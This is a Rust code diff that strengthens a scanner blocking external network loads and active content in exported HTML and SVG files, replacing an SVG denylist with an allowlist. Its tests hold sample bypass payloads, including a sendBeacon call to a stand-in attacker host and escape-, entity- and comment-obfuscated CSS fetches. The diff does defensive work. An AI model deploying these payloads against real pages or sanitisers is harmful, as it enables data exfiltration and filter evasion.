@@ -434,10 +434,11 @@ pub(crate) fn find_html_tag_end(slice: &str) -> Option<usize> {
     None
 }
 
-/// Scan `.html` (or `.svg` `<style>`) source for external `http(s)://` or protocol-relative `//`
-/// resource-loading constructs (`<script src=`, `<link href=`, `@import`, `fetch(`, `XMLHttpRequest`,
-/// dynamic `import(`, static ES `import ... from`) across multi-line markup while ignoring XML
-/// namespaces and literal URLs in prose/captions.
+/// Scan `.html` (or `.svg` `<style>`) source for external `http(s)://`, `ws(s)://`, or
+/// protocol-relative `//` resource-loading constructs (`<script src=`, `<link href=`, `@import`,
+/// CSS `url(...)`, `fetch(`, `XMLHttpRequest`, `sendBeacon`, `WebSocket`, `EventSource`,
+/// `Worker`, `SharedWorker`, `importScripts`, dynamic `import(`, multi-line ES `import`/`export ... from`)
+/// across multi-line markup while ignoring literal prose URLs.
 pub(crate) fn find_blocked_external_resource(html: &str) -> Option<(usize, String)> {
     let low = html.to_ascii_lowercase();
     if let Some(hit) = scan_html_tag_attr_url(html, &low, "<script", "src") {
@@ -449,7 +450,21 @@ pub(crate) fn find_blocked_external_resource(html: &str) -> Option<(usize, Strin
     if let Some(hit) = scan_keyword_external_url(html, &low, "@import") {
         return Some(hit);
     }
-    for kw in ["fetch(", "import(", ".open("] {
+    if let Some(hit) = scan_css_url_external(html, &low) {
+        return Some(hit);
+    }
+    for kw in [
+        "fetch(",
+        "import(",
+        ".open(",
+        "sendbeacon(",
+        "websocket(",
+        "eventsource(",
+        "worker(",
+        "sharedworker(",
+        "importscripts(",
+        "image-set(",
+    ] {
         if let Some(hit) = scan_call_external_url(html, &low, kw) {
             return Some(hit);
         }
@@ -467,12 +482,41 @@ fn line_number_at(s: &str, byte_idx: usize) -> usize {
 
 fn is_blocked_external_url(url: &str) -> bool {
     let u = url.trim().to_ascii_lowercase();
-    if u.starts_with("http://www.w3.org/") || u.starts_with("https://www.w3.org/") {
-        return false;
-    }
     u.starts_with("https://")
         || u.starts_with("http://")
+        || u.starts_with("wss://")
+        || u.starts_with("ws://")
         || (u.starts_with("//") && u.len() > 2 && !u[2..].starts_with('/'))
+}
+
+fn preceded_by_js_new(low: &str, start: usize) -> bool {
+    let before = low[..start].trim_end();
+    let Some(prefix) = before.strip_suffix("new") else {
+        return false;
+    };
+    prefix.is_empty()
+        || !(prefix.as_bytes()[prefix.len() - 1].is_ascii_alphanumeric()
+            || matches!(prefix.as_bytes()[prefix.len() - 1], b'_' | b'$'))
+}
+
+fn scan_css_url_external(html: &str, low: &str) -> Option<(usize, String)> {
+    let mut pos = 0usize;
+    while let Some(rel) = low[pos..].find("url(") {
+        let start = pos + rel;
+        let prev_ok = start == 0
+            || !(low.as_bytes()[start - 1].is_ascii_alphanumeric()
+                || matches!(low.as_bytes()[start - 1], b'_' | b'-'));
+        pos = start + 4;
+        if !prev_ok || preceded_by_js_new(low, start) {
+            continue;
+        }
+        if let Some(val) = read_attr_or_quoted_value(&html[pos..])
+            && is_blocked_external_url(val)
+        {
+            return Some((line_number_at(html, start), val.trim().to_string()));
+        }
+    }
+    None
 }
 
 fn read_attr_or_quoted_value(s: &str) -> Option<&str> {
@@ -581,7 +625,9 @@ fn scan_es_module_from_url(html: &str, low: &str) -> Option<(usize, String)> {
     let mut pos = 0usize;
     while let Some(rel) = low[pos..].find("from") {
         let start = pos + rel;
-        let prev_ok = start == 0 || low.as_bytes()[start - 1].is_ascii_whitespace();
+        let prev_ok = start == 0
+            || low.as_bytes()[start - 1].is_ascii_whitespace()
+            || matches!(low.as_bytes()[start - 1], b'}' | b'*');
         let after = start + 4;
         let next_ok = low
             .as_bytes()
@@ -591,8 +637,14 @@ fn scan_es_module_from_url(html: &str, low: &str) -> Option<(usize, String)> {
         if !(prev_ok && next_ok) {
             continue;
         }
-        let line_start = html[..start].rfind('\n').map_or(0, |i| i + 1);
-        if !low[line_start..start].contains("import") {
+        let mut win_start = start.saturating_sub(2048);
+        while win_start < start && !low.is_char_boundary(win_start) {
+            win_start += 1;
+        }
+        let ctx_full = &low[win_start..start];
+        let ctx = ctx_full.rsplit_once(';').map_or(ctx_full, |(_, tail)| tail);
+        let ctx = ctx.rsplit_once("<script").map_or(ctx, |(_, tail)| tail);
+        if !contains_js_keyword(ctx, "import") && !contains_js_keyword(ctx, "export") {
             continue;
         }
         let trimmed = html[after..].trim_start();
@@ -606,7 +658,268 @@ fn scan_es_module_from_url(html: &str, low: &str) -> Option<(usize, String)> {
     None
 }
 
-fn scan_svg_tag_attrs(tag_body: &str) -> Option<String> {
+fn contains_js_keyword(haystack: &str, kw: &str) -> bool {
+    let mut pos = 0usize;
+    while let Some(rel) = haystack[pos..].find(kw) {
+        let start = pos + rel;
+        let end = start + kw.len();
+        let prev_ok = start == 0
+            || !(haystack.as_bytes()[start - 1].is_ascii_alphanumeric()
+                || matches!(haystack.as_bytes()[start - 1], b'_' | b'$'));
+        let next_ok = end >= haystack.len()
+            || !(haystack.as_bytes()[end].is_ascii_alphanumeric()
+                || matches!(haystack.as_bytes()[end], b'_' | b'$'));
+        if prev_ok && next_ok {
+            return true;
+        }
+        pos = end;
+    }
+    false
+}
+
+const ALLOWED_STATIC_SVG_ELEMENTS: &[&str] = &[
+    "svg",
+    "g",
+    "defs",
+    "symbol",
+    "use",
+    "title",
+    "desc",
+    "style",
+    "path",
+    "rect",
+    "circle",
+    "ellipse",
+    "line",
+    "polyline",
+    "polygon",
+    "text",
+    "tspan",
+    "textpath",
+    "image",
+    "lineargradient",
+    "radialgradient",
+    "stop",
+    "pattern",
+    "clippath",
+    "mask",
+    "marker",
+    "filter",
+    "feblend",
+    "fecolormatrix",
+    "fecomponenttransfer",
+    "fefuncr",
+    "fefuncg",
+    "fefuncb",
+    "fefunca",
+    "fecomposite",
+    "feconvolvematrix",
+    "fediffuselighting",
+    "fedisplacementmap",
+    "fedistantlight",
+    "fedropshadow",
+    "feflood",
+    "fegaussianblur",
+    "femerge",
+    "femergenode",
+    "femorphology",
+    "feoffset",
+    "fepointlight",
+    "fespecularlighting",
+    "fespotlight",
+    "fetile",
+    "feturbulence",
+    "switch",
+    "view",
+];
+
+fn is_allowed_svg_xmlns_uri(uri: &str) -> bool {
+    let norm = uri.trim().to_ascii_lowercase();
+    matches!(
+        norm.as_str(),
+        "http://www.w3.org/2000/svg"
+            | "http://www.w3.org/1999/xlink"
+            | "http://www.w3.org/xml/1998/namespace"
+    )
+}
+
+fn is_safe_svg_raster_data_uri(uri: &str) -> bool {
+    let norm = uri.trim().to_ascii_lowercase();
+    norm.starts_with("data:image/png;base64,")
+        || norm.starts_with("data:image/jpeg;base64,")
+        || norm.starts_with("data:image/jpg;base64,")
+        || norm.starts_with("data:image/webp;base64,")
+}
+
+fn scan_unsafe_svg_css(css: &str, ctx: &str) -> Option<String> {
+    if css.contains('\\') {
+        return Some(format!("CSS escape sequence inside {ctx}"));
+    }
+    if css.contains('&') {
+        return Some(format!("XML entity inside {ctx}"));
+    }
+    if css.contains("/*") {
+        return Some(format!("CSS comment inside {ctx}"));
+    }
+    let low = css.to_ascii_lowercase();
+    for bad in [
+        "@import",
+        "expression(",
+        "-moz-binding",
+        "behavior:",
+        "image-set(",
+    ] {
+        if low.contains(bad) {
+            return Some(format!("disallowed CSS directive `{bad}` inside {ctx}"));
+        }
+    }
+    let mut pos = 0usize;
+    while let Some(rel) = low[pos..].find("url(") {
+        let start = pos + rel;
+        pos = start + 4;
+        let rest = css[pos..].trim_start();
+        let Some(close_rel) = rest.find(')') else {
+            return Some(format!("unterminated CSS `url(...)` inside {ctx}"));
+        };
+        let mut inner = rest[..close_rel].trim();
+        if inner.len() >= 2
+            && ((inner.starts_with('"') && inner.ends_with('"'))
+                || (inner.starts_with('\'') && inner.ends_with('\'')))
+        {
+            inner = inner[1..inner.len() - 1].trim();
+        }
+        if !inner.starts_with('#') || inner.len() < 2 {
+            return Some(format!("non-local CSS `url(...)` target inside {ctx}"));
+        }
+    }
+    None
+}
+
+fn is_safe_w3c_svg_public_doctype(decl: &str) -> bool {
+    let decl_low = decl.to_ascii_lowercase();
+    if decl_low.contains("system") || !decl_low.starts_with("!doctype") {
+        return false;
+    }
+    let mut pos = 0usize;
+    while let Some(rel) = decl[pos..].find(['"', '\'']) {
+        let q_idx = pos + rel;
+        let q = decl.as_bytes()[q_idx] as char;
+        let after = &decl[q_idx + 1..];
+        let Some(end) = after.find(q) else {
+            return false;
+        };
+        let val = after[..end].trim();
+        let val_low = val.to_ascii_lowercase();
+        if is_blocked_external_url(val)
+            && !val_low.starts_with("http://www.w3.org/graphics/svg/")
+            && !val_low.starts_with("https://www.w3.org/graphics/svg/")
+        {
+            return false;
+        }
+        pos = q_idx + 1 + end + 1;
+    }
+    true
+}
+
+const CSS_VALUED_SVG_ATTRS: &[&str] = &[
+    "style",
+    "fill",
+    "stroke",
+    "filter",
+    "mask",
+    "clip-path",
+    "marker",
+    "marker-start",
+    "marker-mid",
+    "marker-end",
+    "cursor",
+    "background",
+    "background-image",
+    "color",
+    "stop-color",
+    "flood-color",
+    "lighting-color",
+    "shape-outside",
+    "offset-path",
+];
+
+fn validate_svg_attr_value(
+    local_tag: &str,
+    raw_name: &str,
+    name_low: &str,
+    local_attr: &str,
+    val_slice: &str,
+) -> Option<String> {
+    if name_low == "xmlns" || name_low.starts_with("xmlns:") {
+        if !is_allowed_svg_xmlns_uri(val_slice) {
+            return Some(format!(
+                "disallowed XML namespace `{val_slice}` in `{raw_name}`"
+            ));
+        }
+        return None;
+    }
+    let compact: String = val_slice
+        .chars()
+        .filter(|c| !c.is_control() && !c.is_whitespace())
+        .collect::<String>()
+        .to_ascii_lowercase();
+    if compact.contains("&#") {
+        return Some(format!(
+            "XML character reference inside attribute `{raw_name}`"
+        ));
+    }
+    if (CSS_VALUED_SVG_ATTRS.contains(&local_attr)
+        || compact.contains("url(")
+        || compact.contains("image-set("))
+        && let Some(reason) = scan_unsafe_svg_css(val_slice, &format!("attribute `{raw_name}`"))
+    {
+        return Some(reason);
+    }
+    if local_attr == "href" {
+        if local_tag == "image" {
+            if !is_safe_svg_raster_data_uri(val_slice) {
+                return Some(format!("disallowed `<image>` href target in `{raw_name}`"));
+            }
+            return None;
+        }
+        let trimmed = val_slice.trim();
+        if !trimmed.starts_with('#')
+            || trimmed.len() < 2
+            || trimmed.contains('&')
+            || trimmed.chars().any(char::is_whitespace)
+        {
+            return Some(format!("non-local href target in attribute `{raw_name}`"));
+        }
+        return None;
+    }
+    if compact.contains("javascript:")
+        || compact.contains("vbscript:")
+        || compact.contains("data:text/html")
+        || compact.contains("data:image/svg")
+    {
+        return Some(format!("active URI scheme in attribute `{raw_name}`"));
+    }
+    if is_blocked_external_url(val_slice)
+        || [
+            "url(http://",
+            "url(https://",
+            "url(//",
+            "url('http://",
+            "url('https://",
+            "url('//",
+            "url(\"http://",
+            "url(\"https://",
+            "url(\"//",
+        ]
+        .iter()
+        .any(|pat| compact.contains(pat))
+    {
+        return Some(format!("external resource URL in attribute `{raw_name}`"));
+    }
+    None
+}
+
+fn scan_svg_tag_attrs(local_tag: &str, tag_body: &str) -> Option<String> {
     let bytes = tag_body.as_bytes();
     let mut i = 0usize;
     while i < bytes.len() {
@@ -662,55 +975,171 @@ fn scan_svg_tag_attrs(tag_body: &str) -> Option<String> {
                 }
                 &tag_body[vs..i]
             };
-            let is_xmlns = name_low == "xmlns" || name_low.starts_with("xmlns:");
-            if !is_xmlns {
-                let compact: String = val_slice
-                    .chars()
-                    .filter(|c| !c.is_control() && !c.is_whitespace())
-                    .collect::<String>()
-                    .to_ascii_lowercase();
-                if compact.contains("&#") {
-                    return Some(format!(
-                        "XML character reference inside attribute `{raw_name}`"
-                    ));
-                }
-                if compact.contains("javascript:")
-                    || compact.contains("vbscript:")
-                    || compact.contains("data:text/html")
-                    || compact.contains("data:image/svg")
-                {
-                    return Some(format!("active URI scheme in attribute `{raw_name}`"));
-                }
-                if is_blocked_external_url(val_slice)
-                    || compact.contains("url(http://")
-                    || compact.contains("url(https://")
-                    || compact.contains("url(//")
-                {
-                    return Some(format!("external resource URL in attribute `{raw_name}`"));
-                }
+            if let Some(reason) =
+                validate_svg_attr_value(local_tag, raw_name, &name_low, local_attr, val_slice)
+            {
+                return Some(reason);
             }
         }
     }
     None
 }
 
+/// Strip balanced `<metadata>...</metadata>` blocks (such as Matplotlib and Inkscape
+/// Dublin Core / RDF provenance blocks) before static SVG allowlist validation. Unclosed
+/// `<metadata>` blocks are left untouched so `find_unsafe_static_svg` rejects them fail-closed.
+pub(crate) fn strip_inert_svg_metadata(svg: &str) -> String {
+    let mut out = String::with_capacity(svg.len());
+    let mut i = 0usize;
+    let mut meta_start: Option<usize> = None;
+    let mut meta_depth: usize = 0;
+    while i < svg.len() {
+        let Some(rel) = svg[i..].find('<') else {
+            if meta_depth == 0 {
+                out.push_str(&svg[i..]);
+            }
+            break;
+        };
+        let lt = i + rel;
+        if meta_depth == 0 {
+            out.push_str(&svg[i..lt]);
+        }
+        let rest = &svg[lt + 1..];
+        let next_i = if rest.starts_with("!--") {
+            match rest.find("-->") {
+                Some(end) => lt + 1 + end + 3,
+                None => svg.len(),
+            }
+        } else if rest.starts_with("![CDATA[") {
+            match rest.find("]]>") {
+                Some(end) => lt + 1 + end + 3,
+                None => svg.len(),
+            }
+        } else if let Some(gt_rel) = find_html_tag_end(rest) {
+            let tag_inner = rest[..gt_rel].trim();
+            let end_i = lt + 1 + gt_rel + 1;
+            let is_close = tag_inner.starts_with('/');
+            let self_close = !is_close && tag_inner.ends_with('/');
+            let name_src = tag_inner
+                .strip_prefix('/')
+                .unwrap_or(tag_inner)
+                .trim_start();
+            let name_end = name_src
+                .find(|c: char| c.is_ascii_whitespace() || c == '/')
+                .unwrap_or(name_src.len());
+            let name_low = name_src[..name_end].to_ascii_lowercase();
+            let local = name_low
+                .rsplit_once(':')
+                .map_or(name_low.as_str(), |(_, l)| l);
+            if local == "metadata" && !self_close {
+                if is_close && meta_depth > 0 {
+                    meta_depth -= 1;
+                    if meta_depth == 0 {
+                        meta_start = None;
+                    }
+                    i = end_i;
+                    continue;
+                } else if !is_close {
+                    if meta_depth == 0 {
+                        meta_start = Some(lt);
+                    }
+                    meta_depth += 1;
+                    i = end_i;
+                    continue;
+                }
+            } else if local == "metadata" && self_close && meta_depth == 0 {
+                i = end_i;
+                continue;
+            }
+            end_i
+        } else {
+            svg.len()
+        };
+        if meta_depth == 0 {
+            out.push_str(&svg[lt..next_i]);
+        }
+        i = next_i;
+    }
+    if meta_depth > 0
+        && let Some(start) = meta_start
+    {
+        out.push_str(&svg[start..]);
+    }
+    out
+}
+
+fn validate_svg_open_tag(trimmed: &str) -> Result<(&str, bool), String> {
+    let self_closing = trimmed.ends_with('/');
+    let name_end = trimmed
+        .find(|c: char| c.is_ascii_whitespace() || c == '/')
+        .unwrap_or(trimmed.len());
+    let raw_tag = &trimmed[..name_end];
+    let tag_low = raw_tag.to_ascii_lowercase();
+    let (prefix_opt, local_tag) = match tag_low.split_once(':') {
+        Some((p, l)) => (Some(p), l),
+        None => (None, tag_low.as_str()),
+    };
+    if let Some(prefix) = prefix_opt
+        && prefix != "svg"
+    {
+        return Err(format!("disallowed XML namespace prefix on `<{raw_tag}>`"));
+    }
+    if !ALLOWED_STATIC_SVG_ELEMENTS.contains(&local_tag) {
+        return Err(format!("disallowed SVG element `<{raw_tag}>`"));
+    }
+    if let Some(reason) = scan_svg_tag_attrs(local_tag, &trimmed[name_end..]) {
+        return Err(reason);
+    }
+    let is_style = local_tag == "style";
+    Ok((raw_tag, is_style && !self_closing))
+}
+
+fn validate_svg_decl(decl: &str) -> Option<String> {
+    let decl_low = decl.to_ascii_lowercase();
+    if decl_low.starts_with("!entity") || decl_low.contains("<!entity") {
+        return Some("`<!ENTITY>` declaration".into());
+    }
+    if decl.contains('[') {
+        return Some("XML internal DTD subset".into());
+    }
+    if !is_safe_w3c_svg_public_doctype(decl) {
+        return Some("disallowed XML `<!` or external DTD declaration".into());
+    }
+    None
+}
+
 /// Strictly scan an `.svg` file before copying into static HTML export (where it may be opened
-/// top-level without a server `Content-Security-Policy: sandbox` header). Rejects active scripts,
-/// SMIL animation/attribute mutators, `foreignObject`, event handlers, entity-obfuscated URIs,
-/// XML stylesheets, and external network fetches.
+/// top-level without a server `Content-Security-Policy: sandbox` header). Enforces an explicit
+/// static SVG element and XML namespace allowlist, local-only `href` and CSS `url(#...)` targets,
+/// and rejects scripts, SMIL, `foreignObject`, `feImage`, event handlers, CSS escapes/entities,
+/// non-XML processing instructions, and external DTDs or network fetches.
 pub(crate) fn find_unsafe_static_svg(svg: &str) -> Option<String> {
     if let Some((line, url)) = find_blocked_external_resource(svg) {
         return Some(format!("external resource `{url}` at line {line}"));
     }
     let bytes = svg.as_bytes();
     let mut i = 0usize;
+    let mut in_style_depth: usize = 0;
+    let mut style_buf = String::new();
     while i < bytes.len() {
         let Some(rel) = svg[i..].find('<') else {
+            if in_style_depth > 0 {
+                style_buf.push_str(&svg[i..]);
+                if let Some(reason) = scan_unsafe_svg_css(&style_buf, "`<style>` body") {
+                    return Some(reason);
+                }
+            }
             break;
         };
         let lt = i + rel;
+        if in_style_depth > 0 {
+            style_buf.push_str(&svg[i..lt]);
+        }
         let rest = &svg[lt + 1..];
         if rest.starts_with("!--") {
+            if in_style_depth > 0 {
+                return Some("XML comment inside `<style>`".into());
+            }
             match rest.find("-->") {
                 Some(end) => {
                     i = lt + 1 + end + 3;
@@ -722,6 +1151,9 @@ pub(crate) fn find_unsafe_static_svg(svg: &str) -> Option<String> {
         if rest.starts_with("![CDATA[") {
             match rest.find("]]>") {
                 Some(end) => {
+                    if in_style_depth > 0 {
+                        style_buf.push_str(&rest[8..end]);
+                    }
                     i = lt + 1 + end + 3;
                     continue;
                 }
@@ -729,9 +1161,11 @@ pub(crate) fn find_unsafe_static_svg(svg: &str) -> Option<String> {
             }
         }
         if rest.starts_with('?') {
-            let pi_low = rest.to_ascii_lowercase();
-            if pi_low.starts_with("?xml-stylesheet") {
-                return Some("`<?xml-stylesheet?>` processing instruction".into());
+            let is_xml_decl = rest.len() >= 5
+                && rest[..4].eq_ignore_ascii_case("?xml")
+                && rest.as_bytes()[4].is_ascii_whitespace();
+            if !is_xml_decl {
+                return Some("disallowed XML processing instruction".into());
             }
             match rest.find("?>") {
                 Some(end) => {
@@ -745,19 +1179,8 @@ pub(crate) fn find_unsafe_static_svg(svg: &str) -> Option<String> {
             let Some(end) = find_html_tag_end(rest) else {
                 return Some("unterminated XML declaration".into());
             };
-            let decl = &rest[..end];
-            let decl_low = decl.to_ascii_lowercase();
-            if decl_low.starts_with("!entity") || decl_low.contains("<!entity") {
-                return Some("`<!ENTITY>` declaration".into());
-            }
-            if decl.contains('[') {
-                return Some("XML internal DTD subset".into());
-            }
-            if !decl_low.starts_with("!doctype") {
-                return Some("disallowed XML `<!` declaration".into());
-            }
-            if decl_low.contains("system") || find_blocked_external_resource(decl).is_some() {
-                return Some("external DTD declaration".into());
+            if let Some(reason) = validate_svg_decl(&rest[..end]) {
+                return Some(reason);
             }
             i = lt + 1 + end + 1;
             continue;
@@ -765,39 +1188,41 @@ pub(crate) fn find_unsafe_static_svg(svg: &str) -> Option<String> {
         let Some(gt_rel) = find_html_tag_end(rest) else {
             return Some("unterminated SVG tag".into());
         };
-        let tag_inner = &rest[..gt_rel];
+        let trimmed = rest[..gt_rel].trim();
         i = lt + 1 + gt_rel + 1;
-        let trimmed = tag_inner.trim_start();
-        if trimmed.starts_with('/') {
+        if let Some(closing) = trimmed.strip_prefix('/') {
+            let close_name = closing
+                .split_whitespace()
+                .next()
+                .unwrap_or("")
+                .to_ascii_lowercase();
+            let close_local = close_name
+                .rsplit_once(':')
+                .map_or(close_name.as_str(), |(_, l)| l);
+            if close_local == "style" && in_style_depth > 0 {
+                in_style_depth -= 1;
+                if in_style_depth == 0 {
+                    if let Some(reason) = scan_unsafe_svg_css(&style_buf, "`<style>` body") {
+                        return Some(reason);
+                    }
+                    style_buf.clear();
+                }
+            }
             continue;
         }
-        let name_end = trimmed
-            .find(|c: char| c.is_ascii_whitespace() || c == '/')
-            .unwrap_or(trimmed.len());
-        let raw_tag = &trimmed[..name_end];
-        let tag_low = raw_tag.to_ascii_lowercase();
-        let local_tag = tag_low
-            .rsplit_once(':')
-            .map_or(tag_low.as_str(), |(_, l)| l);
-        if matches!(
-            local_tag,
-            "script"
-                | "foreignobject"
-                | "animate"
-                | "animatemotion"
-                | "animatetransform"
-                | "set"
-                | "handler"
-                | "listener"
-                | "iframe"
-                | "object"
-                | "embed"
-        ) {
-            return Some(format!("disallowed active SVG element `<{raw_tag}>`"));
+        match validate_svg_open_tag(trimmed) {
+            Ok((_, opens_style)) => {
+                if opens_style {
+                    in_style_depth += 1;
+                }
+            }
+            Err(reason) => return Some(reason),
         }
-        if let Some(reason) = scan_svg_tag_attrs(&trimmed[name_end..]) {
-            return Some(reason);
-        }
+    }
+    if in_style_depth > 0
+        && let Some(reason) = scan_unsafe_svg_css(&style_buf, "`<style>` body")
+    {
+        return Some(reason);
     }
     None
 }
@@ -1228,11 +1653,67 @@ mod tests {
         // Multi-byte UTF-8 across the 240-byte scan window must never panic.
         let utf8_math = format!("fetch(a{})", "α".repeat(130));
         assert_eq!(find_blocked_external_resource(&utf8_math), None);
+
+        // Additional offline-policy bypass vectors: WebSocket wss://, sendBeacon, Worker,
+        // CSS url(...), multi-line ES import/export, and www.w3.org on <script src>.
+        for (label, payload) in [
+            (
+                "wss websocket",
+                r#"<script>new WebSocket("wss://evil.example/ws")</script>"#,
+            ),
+            (
+                "sendBeacon",
+                r#"<script>navigator.sendBeacon("https://evil.example/log", "x")</script>"#,
+            ),
+            (
+                "worker",
+                r#"<script>new Worker("https://evil.example/w.js")</script>"#,
+            ),
+            (
+                "css quoted url",
+                r#"<style>body{background:url('https://evil.example/bg.png')}</style>"#,
+            ),
+            (
+                "multiline es import",
+                "<script type=\"module\">\nimport {\n  foo\n} from \"https://evil.example/m.js\";\n</script>",
+            ),
+            (
+                "w3c script src",
+                r#"<script src="https://www.w3.org/evil.js"></script>"#,
+            ),
+            (
+                "css image-set",
+                r#"<style>div{background:image-set("https://evil.example/a.png" 1x)}</style>"#,
+            ),
+        ] {
+            assert!(
+                find_blocked_external_resource(payload).is_some(),
+                "must detect external resource for `{label}`"
+            );
+        }
+
+        // JS `new URL("https://...")` parses a URL without fetching and must not trigger CDN block.
+        assert_eq!(
+            find_blocked_external_resource(
+                r#"<script>const u = new URL("https://arxiv.org/abs/2401.00001");</script>"#
+            ),
+            None
+        );
     }
 
     #[test]
     fn find_unsafe_static_svg_rejects_active_constructs_and_allows_static_plot() {
-        let safe = r##"<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 100 100"><rect x="0" y="0" width="50" height="50" fill="#224466"/><text x="10" y="20">x &lt; y</text></svg>"##;
+        let safe = r##"<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd">
+<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" viewBox="0 0 100 100">
+  <defs>
+    <linearGradient id="g1"><stop offset="0%" stop-color="#224466"/></linearGradient>
+    <style>rect { stroke: #111; fill: url(#g1); }</style>
+  </defs>
+  <rect x="0" y="0" width="50" height="50" style="fill:url(#g1)"/>
+  <use xlink:href="#g1"/>
+  <text x="10" y="20">x &lt; y</text>
+</svg>"##;
         assert_eq!(find_unsafe_static_svg(safe), None);
 
         for (label, bad) in [
@@ -1269,12 +1750,96 @@ mod tests {
                 "external dtd system",
                 r#"<!DOCTYPE svg SYSTEM "https://evil.example/x.dtd"><svg/>"#,
             ),
+            (
+                "style xml entity url",
+                r#"<svg xmlns="http://www.w3.org/2000/svg"><style>rect{fill:u&#x72;l('https://evil.example/x.svg')}</style></svg>"#,
+            ),
+            (
+                "style css hex escape",
+                r#"<svg xmlns="http://www.w3.org/2000/svg"><style>@\69 mport "https://evil.example/a.css";</style></svg>"#,
+            ),
+            (
+                "style css comment split",
+                r#"<svg xmlns="http://www.w3.org/2000/svg"><style>@import/*x*/"https://evil.example/a.css";</style></svg>"#,
+            ),
+            (
+                "style attr escape",
+                r#"<svg xmlns="http://www.w3.org/2000/svg"><rect style="fill:\75 rl('https://evil.example/x.svg')"/></svg>"#,
+            ),
+            (
+                "style attr named entity",
+                r#"<svg xmlns="http://www.w3.org/2000/svg"><rect style="fill:url(&quot;https://evil.example/x.svg&quot;)"/></svg>"#,
+            ),
+            (
+                "style cdata external url",
+                r#"<svg xmlns="http://www.w3.org/2000/svg"><style><![CDATA[rect{fill:url('https://evil.example/x.svg')}]]></style></svg>"#,
+            ),
+            (
+                "xhtml default xmlns hijack",
+                r#"<svg xmlns="http://www.w3.org/2000/svg"><style xmlns="http://www.w3.org/1999/xhtml"></style></svg>"#,
+            ),
+            (
+                "arbitrary xlink prefix href",
+                r#"<svg xmlns="http://www.w3.org/2000/svg" xmlns:x="http://www.w3.org/1999/xlink"><use x:href="https://evil.example/a.svg#id"/></svg>"#,
+            ),
+            (
+                "feImage element",
+                r#"<svg xmlns="http://www.w3.org/2000/svg"><filter id="f"><feImage href="https://evil.example/a.png"/></filter></svg>"#,
+            ),
+            (
+                "anchor element",
+                r#"<svg xmlns="http://www.w3.org/2000/svg"><a href="https://evil.example">click</a></svg>"#,
+            ),
+            (
+                "style xml comment split",
+                r#"<svg xmlns="http://www.w3.org/2000/svg"><style>@imp<!---->ort "https://evil.example/a.css";</style></svg>"#,
+            ),
+            (
+                "style cdata split",
+                r#"<svg xmlns="http://www.w3.org/2000/svg"><style>@imp<![CDATA[ort "https://evil.example/a.css";]]></style></svg>"#,
+            ),
+            (
+                "style image-set",
+                r#"<svg xmlns="http://www.w3.org/2000/svg"><style>svg{background-image:image-set("https://evil.example/x.png" 1x)}</style></svg>"#,
+            ),
+            (
+                "presentation attr named entity",
+                r#"<svg xmlns="http://www.w3.org/2000/svg"><rect cursor="url(&quot;https://evil.example/c.png&quot;), auto"/></svg>"#,
+            ),
+            (
+                "presentation attr hex escape",
+                r#"<svg xmlns="http://www.w3.org/2000/svg"><rect fill="url(\68ttps://evil.example/p.svg#g)"/></svg>"#,
+            ),
+            (
+                "presentation attr css comment",
+                r#"<svg xmlns="http://www.w3.org/2000/svg"><rect fill="url(/*x*/https://evil.example/a.svg#g)"/></svg>"#,
+            ),
         ] {
             assert!(
                 find_unsafe_static_svg(bad).is_some(),
                 "expected `{label}` SVG to be rejected"
             );
         }
+
+        // Default Matplotlib/Inkscape `<metadata><rdf:RDF>...</metadata>` exports cleanly after stripping.
+        let matplotlib_svg = r##"<?xml version="1.0" encoding="utf-8"?>
+<!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd">
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 100 100">
+  <metadata>
+    <rdf:RDF xmlns:dc="http://purl.org/dc/elements/1.1/" xmlns:cc="http://creativecommons.org/ns#" xmlns:rdf="http://www.w3.org/1999/02/22-rdf-syntax-ns#">
+      <cc:Work><dc:type rdf:resource="http://purl.org/dc/dcmitype/StillImage"/></cc:Work>
+    </rdf:RDF>
+  </metadata>
+  <rect width="10" height="10" fill="#224466"/>
+</svg>"##;
+        let stripped = strip_inert_svg_metadata(matplotlib_svg);
+        assert_eq!(find_unsafe_static_svg(&stripped), None);
+        assert!(!stripped.contains("purl.org"));
+
+        // Unclosed `<metadata>` must remain unstripped so `find_unsafe_static_svg` rejects fail-closed.
+        let unclosed_meta =
+            r#"<svg xmlns="http://www.w3.org/2000/svg"><metadata><script>alert(1)</script></svg>"#;
+        assert!(find_unsafe_static_svg(&strip_inert_svg_metadata(unclosed_meta)).is_some());
     }
 
     #[cfg(unix)]
